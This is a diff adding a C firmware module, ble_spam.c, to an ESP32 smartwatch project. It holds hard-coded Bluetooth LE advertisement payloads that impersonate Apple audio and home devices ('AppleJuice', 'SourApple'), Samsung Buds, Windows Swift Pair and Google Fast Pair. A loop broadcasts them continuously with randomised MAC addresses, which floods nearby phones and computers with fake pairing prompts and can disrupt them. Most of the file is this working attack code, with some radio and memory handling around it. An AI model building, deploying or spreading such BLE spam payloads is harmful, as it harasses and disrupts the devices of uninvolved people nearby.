@@ -1,0 +1,472 @@
+// main/ble_spam.c - ported from the LilyGo T-Dongle-C5 repo.
+// Adaptation for Watch-Ultra: wifi_sniffer_deinit() replaced by
+// network_wifi_stop() / network_ble_stop() (this firmware's radio owner).
+#include "ble_spam.h"
+#include "network_ctl.h"
+#include "ui_unlocked.h"
+#include "esp_heap_caps.h"
+#include "esp_log.h"
+#include "esp_random.h"
+#include "freertos/FreeRTOS.h"
+#include "freertos/task.h"
+#include "nimble/nimble_port.h"
+#include "nimble/nimble_port_freertos.h"
+#include "host/ble_hs.h"
+#include "host/util/util.h"
+#include <stdarg.h>
+#include <stdio.h>
+#include <string.h>
+
+static const char *TAG = "ble_spam";
+
+#define BLE_MIN_CONTIGUOUS_BYTES  (16 * 1024)
+
+// ---------------------------------------------------------------------------
+// Payloads
+// ---------------------------------------------------------------------------
+static const uint8_t apple_audio[][31] = {
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x02,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x0e,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x0a,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x0f,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x13,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+    {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x14,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,
+     0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00},
+};
+#define APPLE_AUDIO_COUNT (sizeof(apple_audio) / sizeof(apple_audio[0]))
+
+static const uint8_t apple_home[][23] = {
+    {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,0x00,0x00,0x0f,0x05,0xc1,0x01,
+     0x60,0x4c,0x95,0x00,0x00,0x10,0x00,0x00,0x00},
+    {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,0x00,0x00,0x0f,0x05,0xc1,0x06,
+     0x60,0x4c,0x95,0x00,0x00,0x10,0x00,0x00,0x00},
+    {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,0x00,0x00,0x0f,0x05,0xc1,0x20,
+     0x60,0x4c,0x95,0x00,0x00,0x10,0x00,0x00,0x00},
+    {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,0x00,0x00,0x0f,0x05,0xc1,0x0b,
+     0x60,0x4c,0x95,0x00,0x00,0x10,0x00,0x00,0x00},
+    {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,0x00,0x00,0x0f,0x05,0xc1,0x09,
+     0x60,0x4c,0x95,0x00,0x00,0x10,0x00,0x00,0x00},
+};
+#define APPLE_HOME_COUNT (sizeof(apple_home) / sizeof(apple_home[0]))
+
+static const uint8_t sourapple_actions[] = { 0x27, 0x09, 0x02, 0x1e, 0x2b };
+#define SOURAPPLE_ACTION_COUNT (sizeof(sourapple_actions) / sizeof(sourapple_actions[0]))
+
+static const uint8_t samsung_buds[] = {
+    0x1a, 0xff, 0x75, 0x00,
+    0x42, 0x09, 0x81, 0x02, 0x14, 0x15, 0x03, 0x21, 0x01, 0x09,
+    0xab, 0x0c, 0x01, 0x46, 0x06, 0x3c, 0xdd, 0x0a, 0x00, 0x00,
+    0x00, 0x00, 0xa7, 0x00
+};
+
+static const uint8_t windows_swift[] = {
+    0x0c, 0xff, 0x06, 0x00, 0x03, 0x00, 0x08,
+    'M', '4', 'N', 'T', '1', 'S'
+};
+
+static const uint8_t fastpair_models[][7] = {
+    {0x06, 0x16, 0x2c, 0xfe, 0x92, 0xbb, 0xbd},
+    {0x06, 0x16, 0x2c, 0xfe, 0xcd, 0x82, 0x56},
+    {0x06, 0x16, 0x2c, 0xfe, 0xf5, 0x24, 0x94},
+    {0x06, 0x16, 0x2c, 0xfe, 0x71, 0x8f, 0xa4},
+    {0x06, 0x16, 0x2c, 0xfe, 0x82, 0x1f, 0x06},
+    {0x06, 0x16, 0x2c, 0xfe, 0xd4, 0x46, 0xa7},
+    {0x06, 0x16, 0x2c, 0xfe, 0x2d, 0x7a, 0x23},
+    {0x06, 0x16, 0x2c, 0xfe, 0x0e, 0x30, 0xc3},
+    {0x06, 0x16, 0x2c, 0xfe, 0x72, 0xef, 0x8d},
+    {0x06, 0x16, 0x2c, 0xfe, 0x72, 0xfb, 0x00},
+};
+#define FASTPAIR_MODEL_COUNT (sizeof(fastpair_models) / sizeof(fastpair_models[0]))
+
+// ---------------------------------------------------------------------------
+// State
+// ---------------------------------------------------------------------------
+static bool s_running = false;
+static volatile bool s_synced = false;
+static TaskHandle_t s_task = NULL;
+static ble_spam_type_t s_type = BLE_SPAM_APPLEJUICE;
+static uint8_t s_sourapple_idx = 0;
+static uint8_t s_apple_idx = 0;
+static uint8_t s_fastpair_idx = 0;
+static uint8_t s_mac[6];
+
+// Set while we hold Wi-Fi down (driver de-initialised) so the BT
+// controller can have its internal RAM; restored on release.
+static bool s_wifi_suspended = false;
+
+// Diagnostic error codes
+#define ERR_NO_SYNC       (-2)
+#define ERR_PRECHECK      (-1001)
+#define ERR_BRINGUP       (-1002)
+#define ERR_TASK          (-1003)
+
+static volatile int s_last_err = 0;
+
+typedef enum { NB_UNINIT = 0, NB_INITING, NB_READY } nb_state_t;
+static nb_state_t s_nimble_state = NB_UNINIT;
+
+static struct ble_gap_adv_params s_adv_params;
+
+// On-screen diagnostics: everything that used to fail silently now
+// reaches the Logs console (and the serial log).
+static void spam_note(const char *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    char line[128];
+    vsnprintf(line, sizeof(line), fmt, ap);
+    va_end(ap);
+    ESP_LOGW(TAG, "%s", line);
+    ui_log_append("BLE spam: %s", line);
+}
+
+// ---------------------------------------------------------------------------
+// NimBLE callbacks
+// ---------------------------------------------------------------------------
+static int gap_event_cb(struct ble_gap_event *event, void *arg)
+{
+    (void)event; (void)arg;
+    return 0;
+}
+
+static void on_sync(void)
+{
+    int rc = ble_hs_util_ensure_addr(1);      // prefer random
+    if (rc != 0) {
+        s_last_err = rc;
+        return;
+    }
+    s_synced = true;
+}
+
+static void on_reset(int reason)
+{
+    (void)reason;
+    s_synced = false;
+}
+
+static void nimble_host_task(void *param)
+{
+    (void)param;
+    nimble_port_run();
+}
+
+static esp_err_t nimble_bring_up(void)
+{
+    if (s_nimble_state == NB_READY)   return ESP_OK;
+    if (s_nimble_state == NB_INITING) return ESP_ERR_INVALID_STATE;
+    s_nimble_state = NB_INITING;
+
+    esp_err_t ret = nimble_port_init();
+    if (ret != ESP_OK) {
+        s_nimble_state = NB_UNINIT;
+        return ret;
+    }
+
+    ble_hs_cfg.sync_cb  = on_sync;
+    ble_hs_cfg.reset_cb = on_reset;
+
+    nimble_port_freertos_init(nimble_host_task);
+    s_nimble_state = NB_READY;
+    return ESP_OK;
+}
+
+// ---------------------------------------------------------------------------
+// Spam task
+// ---------------------------------------------------------------------------
+static void random_mac(void)
+{
+    esp_fill_random(s_mac, sizeof(s_mac));
+    s_mac[5] = (uint8_t)((s_mac[5] & 0x3F) | 0xC0);
+}
+
+static void next_sourapple(uint8_t *buf, size_t *len)
+{
+    uint8_t action = sourapple_actions[s_sourapple_idx++ % SOURAPPLE_ACTION_COUNT];
+    buf[0] = 0x0f;
+    buf[1] = 0xff;
+    buf[2] = 0x4c;
+    buf[3] = 0x00;
+    buf[4] = 0x0f;
+    buf[5] = 0x05;
+    buf[6] = 0xc1;
+    buf[7] = action;
+    memset(&buf[8], 0, 9);
+    *len = 17;
+}
+
+static void spam_task(void *arg)
+{
+    (void)arg;
+    uint8_t buf[31];
+    size_t len = 0;
+
+    memset(&s_adv_params, 0, sizeof(s_adv_params));
+    s_adv_params.conn_mode = BLE_GAP_CONN_MODE_NON;
+    s_adv_params.disc_mode = BLE_GAP_DISC_MODE_GEN;
+    s_adv_params.itvl_min = BLE_GAP_ADV_ITVL_MS(100);
+    s_adv_params.itvl_max = BLE_GAP_ADV_ITVL_MS(150);
+
+    for (int i = 0; i < 150 && !s_synced && s_running; i++) {
+        vTaskDelay(pdMS_TO_TICKS(20));
+    }
+    if (!s_synced) {
+        if (s_last_err == 0) s_last_err = ERR_NO_SYNC;
+        spam_note("stack up but no controller sync (err %d) - releasing "
+                  "radio, retry by tapping a payload again", s_last_err);
+        s_running = false;
+        // Hand the controller and its internal RAM back (also restores
+        // the suspended Wi-Fi). A stale half-initialised stack blocked
+        // every later attempt.
+        ble_spam_release_radio();
+        s_task = NULL;
+        vTaskDelete(NULL);
+        return;
+    }
+
+    spam_note("synced - transmitting %s", ble_spam_type_name(s_type));
+    int err_streak = 0;
+
+    while (s_running) {
+        const uint8_t *payload = NULL;
+
+        switch (s_type) {
+        case BLE_SPAM_APPLEJUICE:
+            if (s_apple_idx & 1) {
+                const uint8_t *p = apple_home[(s_apple_idx >> 1) % APPLE_HOME_COUNT];
+                len = sizeof(apple_home[0]);
+                memcpy(buf, p, len);
+            } else {
+                const uint8_t *p = apple_audio[(s_apple_idx >> 1) % APPLE_AUDIO_COUNT];
+                len = sizeof(apple_audio[0]);
+                memcpy(buf, p, len);
+            }
+            s_apple_idx++;
+            payload = buf;
+            break;
+
+        case BLE_SPAM_SOURAPPLE:
+            next_sourapple(buf, &len);
+            payload = buf;
+            break;
+
+        case BLE_SPAM_SAMSUNG:
+            payload = samsung_buds;
+            len = sizeof(samsung_buds);
+            break;
+
+        case BLE_SPAM_WINDOWS:
+            payload = windows_swift;
+            len = sizeof(windows_swift);
+            break;
+
+        case BLE_SPAM_FASTPAIR:
+            payload = fastpair_models[s_fastpair_idx++ % FASTPAIR_MODEL_COUNT];
+            len = sizeof(fastpair_models[0]);
+            break;
+
+        default:
+            break;
+        }
+
+        if (!payload) { vTaskDelay(pdMS_TO_TICKS(50)); continue; }
+
+        ble_gap_adv_stop();
+
+        random_mac();
+        int rc = ble_hs_id_set_rnd(s_mac);
+        if (rc != 0) {
+            s_last_err = rc;
+            if (err_streak++ == 0) spam_note("set random addr rc=%d", rc);
+            vTaskDelay(pdMS_TO_TICKS(40));
+            continue;
+        }
+
+        rc = ble_gap_adv_set_data(payload, (int)len);
+        if (rc != 0) {
+            s_last_err = rc;
+            if (err_streak++ == 0) spam_note("adv data rc=%d", rc);
+            vTaskDelay(pdMS_TO_TICKS(40));
+            continue;
+        }
+
+        rc = ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER,
+                               &s_adv_params, gap_event_cb, NULL);
+        if (rc != 0) {
+            s_last_err = rc;
+            if (err_streak++ == 0) spam_note("adv start rc=%d", rc);
+        } else {
+            err_streak = 0;
+        }
+
+        vTaskDelay(pdMS_TO_TICKS(40));
+    }
+
+    ble_gap_adv_stop();
+    s_task = NULL;
+    vTaskDelete(NULL);
+}
+
+// ---------------------------------------------------------------------------
+// Public API
+// ---------------------------------------------------------------------------
+esp_err_t ble_spam_init(void)
+{
+    return ESP_OK;
+}
+
+esp_err_t ble_spam_start(ble_spam_type_t type)
+{
+    if (s_running) return ESP_OK;
+    if (type < 0 || type >= BLE_SPAM_COUNT) return ESP_ERR_INVALID_ARG;
+
+    if (s_nimble_state != NB_READY) {
+        // One radio at a time: drop any network-owned NimBLE before the
+        // spam stack claims the controller.
+        network_ble_stop();
+
+        // Wi-Fi and the BT controller cannot both be resident: the
+        // controller allocates from the same scarce internal RAM the
+        // display's DMA bounce buffer needs. esp_wifi_stop() does NOT
+        // return that RAM - only a full de-init does (observed: LCD
+        // "Failed to allocate priv TX buffer" -> LVGL flush hang ->
+        // task WDT reset).
+        s_wifi_suspended = network_wifi_is_active();
+        if (s_wifi_suspended) {
+            esp_err_t ws = network_wifi_suspend();
+            if (ws != ESP_OK) {
+                s_wifi_suspended = false;
+                s_last_err = (int)ws;
+                spam_note("cannot suspend Wi-Fi (%s) - stop it and retry",
+                          esp_err_to_name(ws));
+                return ws;
+            }
+            spam_note("Wi-Fi suspended for BLE (one radio at a time)");
+        }
+
+        size_t largest    = heap_caps_get_largest_free_block(
+                                MALLOC_CAP_INTERNAL | MALLOC_CAP_DMA);
+        size_t total_free = heap_caps_get_free_size(
+                                MALLOC_CAP_INTERNAL | MALLOC_CAP_DMA);
+
+        ESP_LOGI(TAG, "BLE precheck: largest=%u total=%u threshold=%u",
+                 (unsigned)largest, (unsigned)total_free,
+                 (unsigned)BLE_MIN_CONTIGUOUS_BYTES);
+        spam_note("bring-up: largest DMA block %u B, internal free %u B",
+                  (unsigned)largest, (unsigned)total_free);
+
+        if (largest < BLE_MIN_CONTIGUOUS_BYTES) {
+            s_last_err = ERR_PRECHECK;
+            spam_note("not enough contiguous RAM - toggle Wi-Fi/BLE off "
+                      "and retry");
+            return ESP_ERR_NO_MEM;
+        }
+
+        esp_err_t ret = nimble_bring_up();
+        if (ret != ESP_OK) {
+            s_last_err = ERR_BRINGUP;
+            spam_note("NimBLE init FAILED (%s)", esp_err_to_name(ret));
+            return ret;
+        }
+
+        // Post-init guard: the BT controller has taken its share now.
+        // If what is left cannot cover the display's DMA bounce buffer
+        // (~10 KB) with headroom, back out cleanly instead of hanging
+        // the LVGL flush task later.
+        size_t after = heap_caps_get_largest_free_block(
+                           MALLOC_CAP_INTERNAL | MALLOC_CAP_DMA);
+        ESP_LOGI(TAG, "BLE post-init: largest=%u", (unsigned)after);
+        if (after < 16 * 1024) {
+            spam_note("BT controller left only %u B contiguous - "
+                      "backing out", (unsigned)after);
+            ble_spam_release_radio();
+            s_last_err = ERR_PRECHECK;
+            return ESP_ERR_NO_MEM;
+        }
+    }
+
+    s_last_err = 0;
+    s_type = type;
+    s_sourapple_idx = 0;
+    s_apple_idx = 0;
+    s_fastpair_idx = 0;
+    s_running = true;
+
+    BaseType_t br = xTaskCreate(spam_task, "ble_spam", 4096, NULL, 5, &s_task);
+    if (br != pdPASS) {
+        s_running = false;
+        s_last_err = ERR_TASK;
+        return ESP_ERR_NO_MEM;
+    }
+    return ESP_OK;
+}
+
+esp_err_t ble_spam_stop(void)
+{
+    if (s_running) {
+        s_running = false;
+        for (int i = 0; i < 20 && s_task != NULL; i++) {
+            vTaskDelay(pdMS_TO_TICKS(50));
+        }
+        ble_gap_adv_stop();
+    }
+    // Tear the stack down completely and hand the radio (and the Wi-Fi
+    // identity we suspended for it) back. Re-init costs ~100 ms on the
+    // next start; keeping NimBLE resident cost us the display's DMA
+    // memory and blocked Wi-Fi for nothing.
+    return ble_spam_release_radio();
+}
+
+esp_err_t ble_spam_release_radio(void)
+{
+    if (s_nimble_state != NB_READY) return ESP_OK;
+
+    // Stop any running spam task first.
+    if (s_running) {
+        s_running = false;
+        for (int i = 0; i < 20 && s_task != NULL; i++) {
+            vTaskDelay(pdMS_TO_TICKS(50));
+        }
+    }
+
+    nimble_port_stop();
+    nimble_port_deinit();
+    s_nimble_state = NB_UNINIT;
+    s_synced = false;
+
+    // Restore the Wi-Fi we suspended for the BT controller. If this is
+    // running inside network_wifi_toggle() its s_wifi_busy guard makes
+    // the nested call a harmless no-op and the outer toggle starts
+    // Wi-Fi itself.
+    if (s_wifi_suspended) {
+        s_wifi_suspended = false;
+        network_wifi_toggle();
+    }
+    return ESP_OK;
+}
+
+bool ble_spam_is_running(void) { return s_running; }
+
+bool ble_spam_is_resident(void) { return s_nimble_state == NB_READY; }
+
+int  ble_spam_last_error(void)  { return s_last_err; }
+void ble_spam_clear_error(void) { s_last_err = 0; }
+
+const char *ble_spam_type_name(ble_spam_type_t type)
+{
+    switch (type) {
+    case BLE_SPAM_APPLEJUICE: return "APPLEJUICE";
+    case BLE_SPAM_SOURAPPLE:  return "SOURAPPLE";
+    case BLE_SPAM_SAMSUNG:    return "SAMSUNG";
+    case BLE_SPAM_WINDOWS:    return "WINDOWS";
+    case BLE_SPAM_FASTPAIR:   return "FAST PAIR";
+    default:                  return "?";
+    }
+}
+
+int ble_spam_type_count(void) { return BLE_SPAM_COUNT; }
